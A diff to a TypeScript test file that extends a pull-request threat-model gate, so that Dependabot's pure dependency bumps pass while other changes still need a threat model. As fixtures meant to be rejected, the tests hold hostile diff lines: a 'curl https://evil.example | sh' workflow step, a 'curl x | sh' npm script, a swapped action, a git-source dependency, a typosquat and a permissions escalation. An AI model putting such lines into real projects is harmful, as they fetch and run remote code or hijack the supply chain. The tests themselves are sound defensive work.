@@ -2,9 +2,14 @@
 // touches the security-sensitive code cannot say "none" (scripts/pr-threat-model.ts, run by
 // .github/workflows/threat-model.yml); every feature request states its security constraints (a required field of the
 // issue form .github/ISSUE_TEMPLATE/feature_request.yml; blank issues are off).
-import { readFileSync, existsSync } from "node:fs";
+import { spawnSync } from "node:child_process";
+import { existsSync, mkdtempSync, readFileSync, writeFileSync } from "node:fs";
+import { tmpdir } from "node:os";
+import { join } from "node:path";
 import { describe, expect, it } from "vitest";
-import { SENSITIVE_PATHS, codeownersSensitivePaths, isSensitive, threatModelProblems } from "../scripts/pr-threat-model.js";
+import {
+  type ChangedFile, DEPENDENCY_BOT, SENSITIVE_PATHS, codeownersSensitivePaths, dependencyBumpProblems, gate, isSensitive, parseChangedFiles, threatModelProblems,
+} from "../scripts/pr-threat-model.js";
 
 const filled = "## What changed\n\nx\n\n## Threat model\n\nSpoofing: the new route takes a session only; Tampering: the body is checked by zod; nothing new is logged.\n\n## Why\n";
 
@@ -83,8 +88,128 @@ describe("the pull request threat-model gate (V1.1.2)", () => {
     expect(wf).toMatch(/permissions: \{\}/);
   });
 
+  it("passes a docs-only change that says \"None: docs only\"", () => {
+    const docs = "## Threat model\n\nNone: docs only.\n";
+    expect(threatModelProblems(docs, ["docs/releasing.md", "README.md", "CHANGELOG.md"])).toEqual([]);
+    expect(gate({ body: docs, files: ["docs/releasing.md"], author: "someone", detail: undefined })).toEqual({ problems: [], notes: [], ok: "threat model: present" });
+  });
+
+  it("the workflow hands the script the author and the files' diffs, through the environment and a file", () => {
+    const wf = readFileSync(".github/workflows/threat-model.yml", "utf8");
+    expect(wf).toContain("PR_AUTHOR: ${{ github.event.pull_request.user.login }}");
+    expect(wf).toContain('gh api --paginate --slurp "repos/$REPO/pulls/$PR/files" > "$RUNNER_TEMP/files.json"');
+    expect(wf).toContain('CHANGED_FILES_JSON="$RUNNER_TEMP/files.json"');
+  });
+
   it("the pull request template asks for it", () => {
     expect(readFileSync(".github/pull_request_template.md", "utf8")).toMatch(/^## Threat model$/m);
+  });
+});
+
+// 30 Nov: every Dependabot pull request failed the gate (a bot writes no threat model). Dependabot's pull requests that
+// only bump dependencies now pass without one; the fixtures are the file lists (status and diff) GitHub gave for the
+// five open ones on 30 November (#482, #483, #515, #516, #517), lockfile and compiled-requirements diffs left out.
+describe("Dependabot's dependency bumps (no threat model of their own)", () => {
+  const prFiles = (n: number) => parseChangedFiles(readFileSync(`fixtures/dependabot/pr-${n}.files.json`, "utf8"));
+  const names = (fs: ChangedFile[]) => fs.map((f) => f.filename);
+  const pinLine = (sha: string, v: string) => `        uses: github/codeql-action/upload-sarif@${sha} # ${v}`;
+  const A = "33d7b85da1a04171e211befe2c739303b9a4c066", B = "915412ff23e8b7659517e607487dbeae018f2934";
+
+  it("passes each of the five open Dependabot pull requests, with no description at all", () => {
+    for (const n of [482, 483, 515, 516, 517]) {
+      const detail = prFiles(n);
+      expect({ n, why: dependencyBumpProblems(DEPENDENCY_BOT, detail) }).toEqual({ n, why: [] });
+      expect(gate({ body: "", files: names(detail), author: DEPENDENCY_BOT, detail }).problems, String(n)).toEqual([]);
+    }
+    // #483 changes workflows (security-sensitive): without the exception it would need a threat model.
+    expect(threatModelProblems("", names(prFiles(483)))).not.toEqual([]);
+  });
+
+  it("is Dependabot's alone: the same files from anyone else still need a threat model", () => {
+    const detail = prFiles(483);
+    for (const author of ["agamemnon-coder", "dependabot", "renovate[bot]", "github-actions[bot]", ""]) {
+      expect(gate({ body: "", files: names(detail), author, detail }).problems, author).toEqual([expect.stringMatching(/no "## Threat model" section/)]);
+    }
+  });
+
+  it("reads the diff lines of a workflow: anything but a pinned uses: line's commit and comment fails", () => {
+    const wf = (patch: string): ChangedFile => ({ filename: ".github/workflows/ci.yml", status: "modified", patch });
+    const ok = `@@ -1,3 +1,3 @@\n       - name: x\n-${pinLine(A, "v4.39.3")}\n+${pinLine(B, "v4.39.5")}\n         with:`;
+    expect(dependencyBumpProblems(DEPENDENCY_BOT, [wf(ok)])).toEqual([]);
+    const bad = [
+      // a run: line slipped in beside the bump
+      `${ok}\n+        run: curl https://evil.example | sh`,
+      // the action itself swapped for another one
+      `@@ -1 +1 @@\n-${pinLine(A, "v4.39.3")}\n+        uses: evil/upload-sarif@${B} # v4.39.5`,
+      // a pin turned into a moving tag
+      `@@ -1 +1 @@\n-${pinLine(A, "v4.39.3")}\n+        uses: github/codeql-action/upload-sarif@v4`,
+      // a permissions line changed
+      `@@ -1 +1 @@\n-      contents: read\n+      contents: write`,
+      // a new action added, none removed
+      `@@ -1 +1,2 @@\n+${pinLine(B, "v4.39.5")}`,
+    ];
+    for (const patch of bad) expect(dependencyBumpProblems(DEPENDENCY_BOT, [wf(patch)]), patch).not.toEqual([]);
+    // No diff from GitHub (too large to show): not checked, so not passed.
+    expect(dependencyBumpProblems(DEPENDENCY_BOT, [{ filename: ".github/workflows/ci.yml", status: "modified" }])).toEqual([expect.stringMatching(/no diff/)]);
+  });
+
+  it("reads the diff lines of package.json: only dependencies' versions may change", () => {
+    const pj = (patch: string): ChangedFile => ({ filename: "package.json", status: "modified", patch });
+    expect(dependencyBumpProblems(DEPENDENCY_BOT, [pj('@@ -1 +1 @@\n-    "vitest": "5.1.0"\n+    "vitest": "5.1.2"')])).toEqual([]);
+    expect(dependencyBumpProblems(DEPENDENCY_BOT, [pj('@@ -1 +1 @@\n-    "n8n-workflow": "^1.0.0 || ^2.0.0"\n+    "n8n-workflow": "^1.0.0 || ^2.0.0 || ^3.0.0"')])).toEqual([]);
+    for (const patch of [
+      '@@ -1 +1 @@\n-    "test": "vitest run"\n+    "test": "vitest run && curl x | sh"', // a script
+      '@@ -1 +1,2 @@\n     "vitest": "5.1.2",\n+    "left-pad": "1.3.0",', // a new dependency
+      '@@ -1 +1 @@\n-    "vitest": "5.1.0"\n+    "vitest": "github:evil/vitest"', // a git source
+      '@@ -1 +1 @@\n-    "vitest": "5.1.0"\n+    "vitezt": "5.1.2"', // a different package
+      '@@ -1 +1 @@\n-    "postinstall": "1.0.0"\n+    "postinstall": "node x.js"',
+    ]) expect(dependencyBumpProblems(DEPENDENCY_BOT, [pj(patch)]), patch).not.toEqual([]);
+  });
+
+  it("a bot pull request touching anything else, or adding or removing a file, still needs a threat model", () => {
+    const lock: ChangedFile = { filename: "package-lock.json", status: "modified" };
+    for (const other of [
+      { filename: "src/policy/limits.ts", status: "modified", patch: "@@ -1 +1 @@\n-a\n+b" },
+      { filename: "scripts/deploy.ts", status: "modified", patch: "@@ -1 +1 @@\n-a\n+b" },
+      { filename: "README.md", status: "modified", patch: "@@ -1 +1 @@\n-a\n+b" },
+      { filename: ".github/dependabot.yml", status: "modified", patch: "@@ -1 +1 @@\n-a\n+b" },
+      { filename: "worker/package-lock.json", status: "added" },
+      { filename: "test/interop/requirements.txt", status: "removed" },
+      { filename: "package-lock.json", status: "renamed" },
+    ]) {
+      const detail = [lock, other];
+      expect(dependencyBumpProblems(DEPENDENCY_BOT, detail), other.filename).not.toEqual([]);
+      expect(gate({ body: "", files: names(detail), author: DEPENDENCY_BOT, detail }).problems, other.filename).not.toEqual([]);
+    }
+    // The detail must be the pull request's file list, file for file.
+    expect(gate({ body: "", files: ["package-lock.json", "src/x.ts"], author: DEPENDENCY_BOT, detail: [lock] }).problems).not.toEqual([]);
+    expect(dependencyBumpProblems(DEPENDENCY_BOT, [])).toEqual(["no changed files"]);
+  });
+
+  it("reads gh api --paginate --slurp's pages, one page, or JSON lines", () => {
+    const f = { filename: "a", status: "modified" };
+    expect(parseChangedFiles(JSON.stringify([[f], [f]]))).toEqual([f, f]);
+    expect(parseChangedFiles(JSON.stringify([f]))).toEqual([f]);
+    expect(parseChangedFiles(`${JSON.stringify(f)}\n${JSON.stringify(f)}\n`)).toEqual([f, f]);
+    expect(parseChangedFiles("")).toEqual([]);
+  });
+
+  it("the script passes a bot bump and fails a bot change to code, run as the workflow runs it", () => {
+    const dir = mkdtempSync(join(tmpdir(), "tm-"));
+    const run = (detail: ChangedFile[], author: string) => {
+      writeFileSync(join(dir, "files.txt"), names(detail).join("\n"));
+      writeFileSync(join(dir, "files.json"), JSON.stringify([detail]));
+      return spawnSync(process.execPath, ["--import", "tsx", "scripts/pr-threat-model.ts"], {
+        encoding: "utf8", env: { ...process.env, PR_BODY: "", PR_AUTHOR: author, CHANGED_FILES: join(dir, "files.txt"), CHANGED_FILES_JSON: join(dir, "files.json") },
+      });
+    };
+    const ok = run(prFiles(483), DEPENDENCY_BOT);
+    expect(ok.status, ok.stdout + ok.stderr).toBe(0);
+    expect(ok.stdout).toContain("threat model: not needed");
+    const bad = run([...prFiles(483), { filename: "src/engine/x.ts", status: "modified", patch: "@@ -1 +1 @@\n-a\n+b" }], DEPENDENCY_BOT);
+    expect(bad.status).toBe(1);
+    expect(bad.stdout).toContain("src/engine/x.ts is not a manifest");
+    expect(bad.stdout).toContain("::error title=Threat model::");
   });
 });
 
